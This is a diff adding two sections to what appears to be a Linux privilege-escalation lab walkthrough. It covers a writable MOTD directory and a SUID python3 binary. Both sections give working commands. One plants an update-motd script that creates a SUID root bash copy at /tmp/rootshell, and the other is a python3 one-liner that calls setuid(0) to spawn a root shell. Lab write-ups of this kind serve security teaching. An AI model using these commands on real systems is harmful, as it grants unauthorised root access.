@@ -153,6 +153,31 @@ Run `/tmp/rootshell` along with `id` for confirmation
 
 # V6 Writable MOTD Directory
 
+Vulnerability: MOTD Directory writable by  unprivileged users
+
+Plant a script n the MOTD directory
+
+```
+cat > /etc/update-motd.d/99-lab-pwn <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+EOF
+chmod +x /etc/update-motd.d/99-lab-pwn
+```
+
+Open a new SSH session to trigger MOTD scripts
+
+<img width="730" height="82" alt="image" src="https://github.com/user-attachments/assets/4873ab4b-09cf-4436-981a-996bd196df19" />
 
 
+V7 - SUID Binary (python3)
+
+Vulnerability: Custom python 3 binary with SUID bit set
+
+This one is simple and a one liner
+
+```
+/opt/lab/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+id
+```
 
